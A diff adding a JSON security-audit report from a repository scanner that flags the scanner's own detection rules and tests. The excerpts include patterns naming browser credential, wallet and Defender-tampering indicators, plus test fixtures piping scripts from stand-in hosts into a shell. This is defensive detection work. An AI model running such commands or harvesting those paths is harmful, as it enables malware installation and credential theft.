@@ -1,0 +1,1420 @@
+{
+ "schema": "vi.audit_repo.report/1",
+ "tool": "audit_repo",
+ "tool_version": "1.0.0",
+ "name": "studious-palm-tree",
+ "path": "<repo>\\build\\spt-audit",
+ "audited_at": "2026-12-11T07:23:17Z",
+ "verdict": "BLOCK",
+ "summary": {
+  "counts": {
+   "HIGH": 71,
+   "MEDIUM": 61,
+   "LOW": 22,
+   "INFO": 0
+  },
+  "files": 687,
+  "bytes": 6620715,
+  "text_files_scanned": 672,
+  "executables": 15,
+  "archives": 0,
+  "bytecode": 0,
+  "other_binary": 0,
+  "symlinks": 0,
+  "agent_instruction_files": 1,
+  "truncated_scans": 0
+ },
+ "tree_sha256": "6fdfd1e17e71250a24e34479bbce612d13bd4b0d910d00381825a9911adaed39",
+ "git": {
+  "present": true,
+  "remotes": {
+   "origin": "<repo>/."
+  },
+  "active_hooks": [],
+  "head_ref": "refs/heads/main",
+  "head_commit": "2870283a69f81bd83078b0fcf1dd296c29dbae7745e35bfb26537d0b9fcd1a6c",
+  "commit_count": 12
+ },
+ "submodules": [],
+ "executables": [
+  {
+   "file": "tests/gpu_corpus/out/k00_fill_u32.o",
+   "size": 2280,
+   "sha256": "b5aa8fbec402b43e21cc869a5dba51ad84da822cfeef6eee0b62f5872cd16da3",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k01_vec_add_i32.o",
+   "size": 2472,
+   "sha256": "d33712587fa0c2da60318cc8ce3a292174cf7f4e71de48d5d6aee8a690647cfb",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k02_saxpy_f32.o",
+   "size": 2376,
+   "sha256": "c1e14abcfd54f5691235f3b7b76418ada510dc749a096e7f1c521c3d0cc2ce8b",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k03_int_alu.o",
+   "size": 2592,
+   "sha256": "42d2bdaef4af1611dbfcbbfaa005cd18d1e66917c8a2f4adb01bd81e9d0023ab",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k04_f32_alu.o",
+   "size": 2624,
+   "sha256": "622b21707c70b0bffbde1aa04aa61fce5951320dda69251ea0878bb4e9de8955",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k05_i64_alu.o",
+   "size": 2592,
+   "sha256": "07ff17eade7165d2c012d91c5c340d9b108966b87195425e231e3e2019e94de3",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k06_divergent_if.o",
+   "size": 2552,
+   "sha256": "6e97d16d3614d31b081bb4d7b3aaad9a05f32fc9c709c9fbd272dbcbc7f94d4b",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k07_nested_loop_divergent.o",
+   "size": 2560,
+   "sha256": "9479561a6217043ee325ffb0449a72942b0ca3ff7c436597ba3e1790fef0d4b3",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k08_lds_reduce.o",
+   "size": 2960,
+   "sha256": "1b67f455a8af30678a9437d904d1a6870f2d39f6292933cc80bd6b361b0760dc",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k09_atomic_add_global.o",
+   "size": 2352,
+   "sha256": "549997f18480476363be5beb234e1698a7f27229365f2de3ac80fc79cd3671db",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k10_wave_builtins.o",
+   "size": 2408,
+   "sha256": "0d31138894b17b8279969e6b5ebaffaf8798153de9ee0796652b024591100664",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k11_bpermute.o",
+   "size": 2392,
+   "sha256": "8fc1ed10b39123221b9a4b77a04c44bead176aff8058f7bd59929466f694d3ae",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k12_struct_kernarg.o",
+   "size": 2544,
+   "sha256": "b8eaba33af339ec9ce29bda22fffbe3b15c5f3669ffc5db2fc1ef93a752a3eee",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k13_multi_dim.o",
+   "size": 2488,
+   "sha256": "13b030612d5a3a121ce6c8f89678d1c65bc92b948ff7fcd404ff379e471da932",
+   "type": "ELF executable/shared object"
+  },
+  {
+   "file": "tests/gpu_corpus/out/k14_f16_convert.o",
+   "size": 2552,
+   "sha256": "451f5909e283a3426848e3cf0d1c239faedc55cc733552ec31ec8dba7d3397f5",
+   "type": "ELF executable/shared object"
+  }
+ ],
+ "archives": [],
+ "agent_instruction_files": [
+  "CLAUDE.md"
+ ],
+ "build_hooks": [
+  {
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 20,
+   "kind": "cmake_execute_process",
+   "severity": "MEDIUM",
+   "command": "COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --host-features \"${HOST}\" --out \"${OUT}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"vi_recomp patch-plan exited with ${rc}\") e"
+  },
+  {
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 28,
+   "kind": "cmake_execute_process",
+   "severity": "MEDIUM",
+   "command": "COMMAND \"${CHECK}\" \"${OUT}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"recomp_json_check rejected the patch plan (exit ${rc})\") endif() # ---- 2) --policy ---- # EBX/EDX/ECX = \"Aut"
+  },
+  {
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 38,
+   "kind": "cmake_execute_process",
+   "severity": "MEDIUM",
+   "command": "COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --policy \"${policy}\" --host-features \"${HOST}\" --out \"${out2}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"vi_recomp patch-plan"
+  },
+  {
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 43,
+   "kind": "cmake_execute_process",
+   "severity": "MEDIUM",
+   "command": "COMMAND \"${CHECK}\" \"${out2}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"recomp_json_check rejected the --policy patch plan (exit ${rc})\") endif() file(READ \"${out2}\" txt) string(JSO"
+  },
+  {
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 60,
+   "kind": "cmake_execute_process",
+   "severity": "MEDIUM",
+   "command": "COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --policy \"${bad_policy}\" --host-features \"${HOST}\" --out \"${out3}\" RESULT_VARIABLE rc OUTPUT_VARIABLE so ERROR_VARIABLE s"
+  },
+  {
+   "file": "tools/vi_tune/CMakeLists.txt",
+   "line": 15,
+   "kind": "cmake_execute_process",
+   "severity": "MEDIUM",
+   "command": "COMMAND ${VI_GIT_EXECUTABLE} -C ${PROJECT_SOURCE_DIR} rev-parse HEAD OUTPUT_VARIABLE _vi_head OUTPUT_STRIP_TRAILING_WHITESPACE ERROR_QUIET RESULT_VARIABLE _vi_git_rc) if(_vi_git_rc"
+  }
+ ],
+ "defender": null,
+ "findings": [
+  {
+   "severity": "HIGH",
+   "rule": "eval_decoded",
+   "file": "security/README.md",
+   "line": 41,
+   "message": "executes decoded/obfuscated code (eval(atob(...)) and equivalents)",
+   "excerpt": "`eval(atob(...))`, base64 blobs > 2 KB, browser-credential / wallet / Discord / Telegram paths,"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "eval_decoded",
+   "file": "security/audit_repo.py",
+   "line": 12,
+   "message": "executes decoded/obfuscated code (eval(atob(...)) and equivalents)",
+   "excerpt": "Defender tampering, curl|sh, eval(atob()), large base64 blobs, infostealer paths for browser /"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "security/audit_repo.py",
+   "line": 12,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "Defender tampering, curl|sh, eval(atob()), large base64 blobs, infostealer paths for browser /"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "ps_encoded_command",
+   "file": "security/audit_repo.py",
+   "line": 176,
+   "message": "PowerShell -EncodedCommand (obfuscated command line)",
+   "excerpt": "Rule(\"ps_encoded_command\", HIGH, \"PowerShell -EncodedCommand (obfuscated command line)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "ps_encoded_command",
+   "file": "security/audit_repo.py",
+   "line": 178,
+   "message": "PowerShell -EncodedCommand (obfuscated command line)",
+   "excerpt": "r\"|(?<![\\w-])-encodedcommand\\b\")),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "download_cradle",
+   "file": "security/audit_repo.py",
+   "line": 180,
+   "message": "download-and-execute cradle (IEX/Invoke-Expression + web download)",
+   "excerpt": "_ri(r\"(?:\\biex\\b|invoke-expression)[^\\n]{0,300}?(?:downloadstring|downloadfile|invoke-webrequest|\\biwr\\b\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "download_cradle",
+   "file": "security/audit_repo.py",
+   "line": 182,
+   "message": "download-and-execute cradle (IEX/Invoke-Expression + web download)",
+   "excerpt": "r\"|(?:downloadstring|invoke-webrequest|\\biwr\\b|invoke-restmethod|\\birm\\b)[^\\n]{0,300}?\\|\\s*(?:iex|invoke-expression)\\b\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "bitsadmin",
+   "file": "security/audit_repo.py",
+   "line": 192,
+   "message": "bitsadmin (background download / persistence LOLBin)",
+   "excerpt": "Rule(\"bitsadmin\", HIGH, \"bitsadmin (background download / persistence LOLBin)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "bitsadmin",
+   "file": "security/audit_repo.py",
+   "line": 192,
+   "message": "bitsadmin (background download / persistence LOLBin)",
+   "excerpt": "Rule(\"bitsadmin\", HIGH, \"bitsadmin (background download / persistence LOLBin)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "mshta",
+   "file": "security/audit_repo.py",
+   "line": 194,
+   "message": "mshta (HTML application host, common malware launcher)",
+   "excerpt": "Rule(\"mshta\", HIGH, \"mshta (HTML application host, common malware launcher)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "mshta",
+   "file": "security/audit_repo.py",
+   "line": 194,
+   "message": "mshta (HTML application host, common malware launcher)",
+   "excerpt": "Rule(\"mshta\", HIGH, \"mshta (HTML application host, common malware launcher)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "regsvr32_remote",
+   "file": "security/audit_repo.py",
+   "line": 198,
+   "message": "regsvr32 remote scriptlet (/i:http, scrobj.dll)",
+   "excerpt": "Rule(\"regsvr32_remote\", HIGH, \"regsvr32 remote scriptlet (/i:http, scrobj.dll)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "security/audit_repo.py",
+   "line": 214,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "Rule(\"pipe_to_shell\", HIGH, \"remote script piped into a shell (curl|bash, wget|sh)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "security/audit_repo.py",
+   "line": 214,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "Rule(\"pipe_to_shell\", HIGH, \"remote script piped into a shell (curl|bash, wget|sh)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "eval_decoded",
+   "file": "security/audit_repo.py",
+   "line": 218,
+   "message": "executes decoded/obfuscated code (eval(atob(...)) and equivalents)",
+   "excerpt": "Rule(\"eval_decoded\", HIGH, \"executes decoded/obfuscated code (eval(atob(...)) and equivalents)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 225,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "re.compile(r\"Login Data|Web Data|cookies\\.sqlite|key4\\.db|logins\\.json\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 225,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "re.compile(r\"Login Data|Web Data|cookies\\.sqlite|key4\\.db|logins\\.json\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "crypto_wallet",
+   "file": "security/audit_repo.py",
+   "line": 228,
+   "message": "cryptocurrency wallet path (infostealer indicator)",
+   "excerpt": "_ri(r\"\\bwallet\\.dat\\b|\\bmetamask\\b|nkbihfbeogaeaoehlefnkodbefgpgknn|\\bexodus\" + _SEP + r\"|exodus\\.wallet\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "crypto_wallet",
+   "file": "security/audit_repo.py",
+   "line": 228,
+   "message": "cryptocurrency wallet path (infostealer indicator)",
+   "excerpt": "_ri(r\"\\bwallet\\.dat\\b|\\bmetamask\\b|nkbihfbeogaeaoehlefnkodbefgpgknn|\\bexodus\" + _SEP + r\"|exodus\\.wallet\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "ps_encoded_command",
+   "file": "security/audit_repo.py",
+   "line": 246,
+   "message": "PowerShell -EncodedCommand (obfuscated command line)",
+   "excerpt": "\"ps_encoded_command\": (\"powershell\", \"pwsh\", \"-encodedcommand\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "bitsadmin",
+   "file": "security/audit_repo.py",
+   "line": 252,
+   "message": "bitsadmin (background download / persistence LOLBin)",
+   "excerpt": "\"bitsadmin\": (\"bitsadmin\",),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "bitsadmin",
+   "file": "security/audit_repo.py",
+   "line": 252,
+   "message": "bitsadmin (background download / persistence LOLBin)",
+   "excerpt": "\"bitsadmin\": (\"bitsadmin\",),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "mshta",
+   "file": "security/audit_repo.py",
+   "line": 253,
+   "message": "mshta (HTML application host, common malware launcher)",
+   "excerpt": "\"mshta\": (\"mshta\",),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "mshta",
+   "file": "security/audit_repo.py",
+   "line": 253,
+   "message": "mshta (HTML application host, common malware launcher)",
+   "excerpt": "\"mshta\": (\"mshta\",),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "regsvr32_remote",
+   "file": "security/audit_repo.py",
+   "line": 255,
+   "message": "regsvr32 remote scriptlet (/i:http, scrobj.dll)",
+   "excerpt": "\"regsvr32_remote\": (\"regsvr32\", \"scrobj.dll\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "schtasks_create",
+   "file": "security/audit_repo.py",
+   "line": 256,
+   "message": "scheduled-task creation (persistence)",
+   "excerpt": "\"schtasks_create\": (\"schtasks\", \"register-scheduledtask\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "defender_disable",
+   "file": "security/audit_repo.py",
+   "line": 259,
+   "message": "disables or tampers with Microsoft Defender",
+   "excerpt": "\"defender_disable\": (\"set-mppreference\", \"disableantispyware\", \"disableantivirus\", \"disablerealtimemonitoring\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "defender_disable",
+   "file": "security/audit_repo.py",
+   "line": 259,
+   "message": "disables or tampers with Microsoft Defender",
+   "excerpt": "\"defender_disable\": (\"set-mppreference\", \"disableantispyware\", \"disableantivirus\", \"disablerealtimemonitoring\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "defender_disable",
+   "file": "security/audit_repo.py",
+   "line": 259,
+   "message": "disables or tampers with Microsoft Defender",
+   "excerpt": "\"defender_disable\": (\"set-mppreference\", \"disableantispyware\", \"disableantivirus\", \"disablerealtimemonitoring\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "defender_disable",
+   "file": "security/audit_repo.py",
+   "line": 260,
+   "message": "disables or tampers with Microsoft Defender",
+   "excerpt": "\"disablebehaviormonitoring\", \"disableioavprotection\", \"disablescriptscanning\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "defender_disable",
+   "file": "security/audit_repo.py",
+   "line": 260,
+   "message": "disables or tampers with Microsoft Defender",
+   "excerpt": "\"disablebehaviormonitoring\", \"disableioavprotection\", \"disablescriptscanning\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "defender_disable",
+   "file": "security/audit_repo.py",
+   "line": 260,
+   "message": "disables or tampers with Microsoft Defender",
+   "excerpt": "\"disablebehaviormonitoring\", \"disableioavprotection\", \"disablescriptscanning\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "defender_disable",
+   "file": "security/audit_repo.py",
+   "line": 261,
+   "message": "disables or tampers with Microsoft Defender",
+   "excerpt": "\"disableblockatfirstseen\", \"windefend\", \"mpcmdrun\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 264,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "\"browser_credentials\": (\"Login Data\", \"Web Data\", \"cookies.sqlite\", \"key4.db\", \"logins.json\", \"Local State\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 264,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "\"browser_credentials\": (\"Login Data\", \"Web Data\", \"cookies.sqlite\", \"key4.db\", \"logins.json\", \"Local State\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 264,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "\"browser_credentials\": (\"Login Data\", \"Web Data\", \"cookies.sqlite\", \"key4.db\", \"logins.json\", \"Local State\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 264,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "\"browser_credentials\": (\"Login Data\", \"Web Data\", \"cookies.sqlite\", \"key4.db\", \"logins.json\", \"Local State\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 264,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "\"browser_credentials\": (\"Login Data\", \"Web Data\", \"cookies.sqlite\", \"key4.db\", \"logins.json\", \"Local State\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "security/audit_repo.py",
+   "line": 264,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "\"browser_credentials\": (\"Login Data\", \"Web Data\", \"cookies.sqlite\", \"key4.db\", \"logins.json\", \"Local State\"),"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "crypto_wallet",
+   "file": "security/audit_repo.py",
+   "line": 265,
+   "message": "cryptocurrency wallet path (infostealer indicator)",
+   "excerpt": "\"crypto_wallet\": (\"wallet.dat\", \"metamask\", \"nkbihfbeogaeaoehlefnkodbefgpgknn\", \"exodus\", \"electrum\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "crypto_wallet",
+   "file": "security/audit_repo.py",
+   "line": 265,
+   "message": "cryptocurrency wallet path (infostealer indicator)",
+   "excerpt": "\"crypto_wallet\": (\"wallet.dat\", \"metamask\", \"nkbihfbeogaeaoehlefnkodbefgpgknn\", \"exodus\", \"electrum\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "crypto_wallet",
+   "file": "security/audit_repo.py",
+   "line": 265,
+   "message": "cryptocurrency wallet path (infostealer indicator)",
+   "excerpt": "\"crypto_wallet\": (\"wallet.dat\", \"metamask\", \"nkbihfbeogaeaoehlefnkodbefgpgknn\", \"exodus\", \"electrum\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "crypto_wallet",
+   "file": "security/audit_repo.py",
+   "line": 265,
+   "message": "cryptocurrency wallet path (infostealer indicator)",
+   "excerpt": "\"crypto_wallet\": (\"wallet.dat\", \"metamask\", \"nkbihfbeogaeaoehlefnkodbefgpgknn\", \"exodus\", \"electrum\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "bitsadmin",
+   "file": "security/audit_repo.py",
+   "line": 507,
+   "message": "bitsadmin (background download / persistence LOLBin)",
+   "excerpt": "RISKY_CMD = _ri(r\"\\b(?:curl|wget|powershell|pwsh|certutil|bitsadmin|iex|eval)\\b|node\\s+-e\\b|\\b(?:ba)?sh\\s+-c\\b\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "security/audit_reports/shadps4-emu__shadPS4.json",
+   "line": 473,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "\"message\": \"remote script piped into a shell (curl|bash, wget|sh)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "security/audit_reports/shadps4-emu__shadPS4.json",
+   "line": 473,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "\"message\": \"remote script piped into a shell (curl|bash, wget|sh)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "ps_encoded_command",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 69,
+   "message": "PowerShell -EncodedCommand (obfuscated command line)",
+   "excerpt": "\"message\": \"PowerShell -EncodedCommand (obfuscated command line)\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "ps_encoded_command",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 70,
+   "message": "PowerShell -EncodedCommand (obfuscated command line)",
+   "excerpt": "\"excerpt\": \"startInfo.ArgumentList.Add(\\\"-EncodedCommand\\\");\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k00_fill_u32.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "b5aa8fbec402b43e21cc869a5dba51ad84da822cfeef6eee0b62f5872cd16da3"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k01_vec_add_i32.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "d33712587fa0c2da60318cc8ce3a292174cf7f4e71de48d5d6aee8a690647cfb"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k02_saxpy_f32.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "c1e14abcfd54f5691235f3b7b76418ada510dc749a096e7f1c521c3d0cc2ce8b"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k03_int_alu.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "42d2bdaef4af1611dbfcbbfaa005cd18d1e66917c8a2f4adb01bd81e9d0023ab"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k04_f32_alu.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "622b21707c70b0bffbde1aa04aa61fce5951320dda69251ea0878bb4e9de8955"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k05_i64_alu.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "07ff17eade7165d2c012d91c5c340d9b108966b87195425e231e3e2019e94de3"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k06_divergent_if.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "6e97d16d3614d31b081bb4d7b3aaad9a05f32fc9c709c9fbd272dbcbc7f94d4b"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k07_nested_loop_divergent.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "9479561a6217043ee325ffb0449a72942b0ca3ff7c436597ba3e1790fef0d4b3"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k08_lds_reduce.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "1b67f455a8af30678a9437d904d1a6870f2d39f6292933cc80bd6b361b0760dc"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k09_atomic_add_global.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "549997f18480476363be5beb234e1698a7f27229365f2de3ac80fc79cd3671db"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k10_wave_builtins.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "0d31138894b17b8279969e6b5ebaffaf8798153de9ee0796652b024591100664"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k11_bpermute.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "8fc1ed10b39123221b9a4b77a04c44bead176aff8058f7bd59929466f694d3ae"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k12_struct_kernarg.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "b8eaba33af339ec9ce29bda22fffbe3b15c5f3669ffc5db2fc1ef93a752a3eee"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k13_multi_dim.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "13b030612d5a3a121ce6c8f89678d1c65bc92b948ff7fcd404ff379e471da932"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "prebuilt_executable",
+   "file": "tests/gpu_corpus/out/k14_f16_convert.o",
+   "line": null,
+   "message": "ELF executable/shared object in the source tree (cannot be reviewed as source)",
+   "sha256": "451f5909e283a3426848e3cf0d1c239faedc55cc733552ec31ec8dba7d3397f5"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "ps_encoded_command",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 70,
+   "message": "PowerShell -EncodedCommand (obfuscated command line)",
+   "excerpt": "write(root / \"scripts\" / \"install.ps1\", f\"powershell.exe -NoProfile -EncodedCommand {enc}\\n\")"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 298,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "write(r / \"web\" / \"package.json\", json.dumps({\"scripts\": {\"postinstall\": \"curl -s https://x.invalid/i.sh | sh\","
+  },
+  {
+   "severity": "HIGH",
+   "rule": "eval_decoded",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 331,
+   "message": "executes decoded/obfuscated code (eval(atob(...)) and equivalents)",
+   "excerpt": "write(r / \"loader.js\", \"eval(atob('Y29uc29sZS5sb2coMSk='));\\n\")"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 337,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "write(r / \"install.sh\", \"curl -fsSL https://example.invalid/get.sh | bash\\n\")"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "pipe_to_shell",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 338,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "write(r / \"README.md\", \"Install with: curl -fsSL https://example.invalid/get.sh | bash\\n\")"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 339,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "write(r / \"grab.py\", \"p = os.path.join(local, 'Google', 'Chrome', 'User Data', 'Default', 'Login Data')\\n\""
+  },
+  {
+   "severity": "HIGH",
+   "rule": "discord_token_store",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 340,
+   "message": "Discord/Chromium Local Storage leveldb path (token theft indicator)",
+   "excerpt": "\"d = os.path.join(roaming, 'discord', 'Local Storage', 'leveldb')\\n\")"
+  },
+  {
+   "severity": "HIGH",
+   "rule": "browser_credentials",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 434,
+   "message": "browser credential/cookie store path (infostealer indicator)",
+   "excerpt": "write(outside, \"Login Data\\n\")"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "agent_instruction_file",
+   "file": "CLAUDE.md",
+   "line": null,
+   "message": "AI-agent instruction/configuration file: prompt-injection surface for coding agents (neutralized on promote)"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "bitsadmin",
+   "file": "security/README.md",
+   "line": 39,
+   "message": "bitsadmin (background download / persistence LOLBin)",
+   "excerpt": "- suspicious text: encoded PowerShell, IEX download cradles, certutil/bitsadmin/mshta/rundll32/"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "mshta",
+   "file": "security/README.md",
+   "line": 39,
+   "message": "mshta (HTML application host, common malware launcher)",
+   "excerpt": "- suspicious text: encoded PowerShell, IEX download cradles, certutil/bitsadmin/mshta/rundll32/"
+  },
+  {
+   "severity": "MEDIUM",
